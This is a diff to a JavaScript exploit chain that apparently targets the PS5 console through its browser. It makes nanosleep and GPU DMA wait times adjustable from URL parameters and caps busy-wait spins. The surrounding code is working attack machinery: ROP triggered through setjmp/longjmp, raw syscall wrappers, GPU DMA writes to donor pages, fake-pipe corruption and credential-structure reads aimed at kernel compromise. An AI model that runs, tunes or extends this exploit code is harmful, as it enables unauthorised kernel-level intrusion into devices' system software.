@@ -2,6 +2,28 @@
 // Set PS5_FAST_BOOT so shared helpers can skip diagnostic-only work.
 window.__PS5_FAST_BOOT = true;
 
+// Speed tunables (adapted from eymenhuda's tested v1.0.6/v1.0.7 defaults).
+// Override from the URL for A/B testing:
+//   ?wait=<ms>     p12_setup_wait() nanosleep duration (default 1 ms)
+//   ?copywait=<ms> floor for the wait right after each GPU copy (default 1 ms)
+//   ?spin=<ms>     cap for p12fdSpin() busy-wait calls (default 2 ms; 0 caused failures)
+//   ?gpuwait=<ms>  the one long GPU DMA completion wait (default 1000 ms)
+const P12_QUERY = (function () {
+  try { return window.location.search || ''; } catch (e) { return ''; }
+})();
+function p12_query_ms(name, fallback) {
+  const m = new RegExp('[?&]' + name + '=(\\d+)').exec(P12_QUERY);
+  if (!m) return fallback;
+  const v = Number(m[1]);
+  return Number.isFinite(v) ? Math.max(0, Math.min(5000, v)) : fallback;
+}
+const P12_WAIT_MS = p12_query_ms('wait', 1);
+const P12_WAIT_NS = P12_WAIT_MS * 1000000;
+const P12_GPU_COPY_WAIT_MS = p12_query_ms('copywait', 1);
+const P12_GPU_COPY_WAIT_NS = P12_GPU_COPY_WAIT_MS * 1000000;
+const P12_SPIN_MS = p12_query_ms('spin', 2);
+const P12_GPU_WAIT_NS = p12_query_ms('gpuwait', 1000) * 1000000;
+
 // Inlined from src/poc/payload.js to avoid the dynamic load on the boot path.
 function poc_syscall(id, args = []) {
   return { rax: id, address: native_context.targets.syscall_wrapper, args: args };
@@ -2370,7 +2392,8 @@ return;
     const p12_ibd_off = p12_map_off + 0x80;
     const p12_sub_off = p12_map_off + 0x100;
     const p12_ts_off = p12_map_off + 0x140;
-    let p12WaitNs = 100000000;
+    let p12WaitNs = P12_WAIT_NS;
+    let p12GpuCopyWaitPending = false;
     const p12_data_off = p12_map_off + 0x1000;
     const p12_src_off = p12_data_off;
     const p12_dst_off = p12_data_off + 0x200;
@@ -2455,6 +2478,7 @@ return;
     };
 
     const p12_setup_gpu_copy = (src_va, len) => {
+      p12GpuCopyWaitPending = true;
       p12_write_copy_cmd(src_va, p12_dst_va, len);
       p12_frame(54, p12GcL, 0xC0108102, p12_sub_va, 0);
       seed_result(RESULT_OFF);
@@ -2462,10 +2486,17 @@ return;
       setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
     };
     const p12_setup_wait = () => {
+      // The wait right after each GPU copy must let the DMA land (>=1 ms);
+      // other waits follow ?wait=.
+      let waitNs = p12WaitNs;
+      if (p12GpuCopyWaitPending) {
+        if (waitNs < P12_GPU_COPY_WAIT_NS) waitNs = P12_GPU_COPY_WAIT_NS;
+        p12GpuCopyWaitPending = false;
+      }
       // Rewrite timespec every call so stage/module-list overlap can never
       // corrupt the wait duration on non-0x14000 alignments.
       stage_write64(stage_view, p12_ts_off, 0);
-      stage_write64(stage_view, p12_ts_off + 8, p12WaitNs);
+      stage_write64(stage_view, p12_ts_off + 8, waitNs);
       p12_frame(240, stage.backing + p12_ts_off, 0, 0);
       seed_result(RESULT_OFF);
       seed_result(SIGFAIL_OFF);
@@ -2606,7 +2637,7 @@ return;
     const p12fdPageVa = (i) => (i < P12FD_PAGES ? p12v_va + i * 0x4000 : p12fdV2_va + (i - P12FD_PAGES) * 0x4000);
 
     // Warm every donor page through its own GPU PTE before free/COW.
-    p12WaitNs = 50000000;
+    p12WaitNs = P12_WAIT_NS;
     p12_setup_gpu_copy(p12v_va + 0x0, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
     p12_setup_gpu_copy(p12v_va + 0x4000, 8); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -5137,7 +5168,7 @@ return;
       p12fdPayPages.maxK = 12;
       p12fdPayPages.maxFd = 0x1000;
       p12fdPayPages.length = 0;
-      p12WaitNs = 50000000;
+      p12WaitNs = P12_WAIT_NS;
     }
     if (p12fdPayPages.r) {
       p12_setup_gpu_copy(p12fdPageVa(0), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -6990,7 +7021,7 @@ return;
       p12fdPayPages.maxK = 24;
       p12fdPayPages.maxFd = 0x2000;
       p12fdPayPages.length = 0;
-      p12WaitNs = 50000000;
+      p12WaitNs = P12_WAIT_NS;
     }
     if (p12fdPayPages.r) {
       p12_setup_gpu_copy(p12fdPageVa(0), 0x1000); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
@@ -8790,7 +8821,7 @@ return;
       probePost('p12fd-scan-progress', 'p=255|payPages=' + p12fdPayPages.length);
     }
     if (p12fdPayPages.r) probePost('p12fd-retry2-scan', 'payPages=' + p12fdPayPages.length);
-    p12WaitNs = 100000000;
+    p12WaitNs = P12_WAIT_NS;
 
     const p12fdAll = p12fdScans;
     const p12fdPgSum = p12fdPayPages.length
@@ -9418,7 +9449,9 @@ if (p12fdPostDiag2Lo !== p12fdFcredLo) {
 // original setjmp/longjmp triggers. Do not wrap it in a helper function; run
 // the pointer reads in this top-level loop instead.
 let p12fdPipePeer = null, p12fdPipeBuf = null, p12fdPipeOps = null, p12fdPipePair = null;
-const p12fdSpin = (ms) => { const p12fdUntil = Date.now() + ms; while (Date.now() < p12fdUntil) {} };
+// Busy-wait capped by P12_SPIN_MS (?spin=<ms>); the old code spun the full
+// 100-150 ms on every call (52 calls = ~7.4 s of blocked main thread).
+const p12fdSpin = (ms) => { const dur = Math.min(ms, P12_SPIN_MS); const p12fdUntil = Date.now() + dur; while (Date.now() < p12fdUntil) {} };
 // ---- pipe_peer at pipe+0xE0: safe low32 read ----
 // f_count at P+4 (pipe+0xE4) is high32 of the peer pointer (= same heap
 // high32 as pipePtr, nonzero/not ffffffff). Avoid the high32 read at P+4
@@ -10050,14 +10083,13 @@ triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
 const p12GpSub = stage_view.getUint32(RESULT_OFF, true);
 probePost('p12fd-gpu-dma-submit', `io=0x${hex32(p12GpSub)}|src=0x${p12_src_va.toString(16)}|dst=0x${p12CopyVa.toString(16)}|k1=${k1Count}`);
  p12fdSpin(150);
- p12WaitNs = 1000000000;
+ p12WaitNs = P12_GPU_WAIT_NS;
  p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
  const p12GpWait = stage_view.getUint32(RESULT_OFF, true);
  probePost('p12fd-gpu-dma-wait', `ns=0x${hex32(p12GpWait)}|wait=1s|k1=${k1Count}`);
  p12fdSpin(150);
- // Fast path fix: the 1s wait above was only for this GPU DMA wait.
- // Restore the 100ms wait used by all subsequent p12_setup_wait() calls.
- p12WaitNs = 100000000;
+ // Restore the default short wait used by all subsequent p12_setup_wait() calls.
+ p12WaitNs = P12_WAIT_NS;
  stage_write64(stage_view, p12_ts_off, 0);
  stage_write64(stage_view, p12_ts_off + 8, p12WaitNs);
 // consume the 8-byte fake-pipe write (resets cnt/in/out), then write back the original leaf
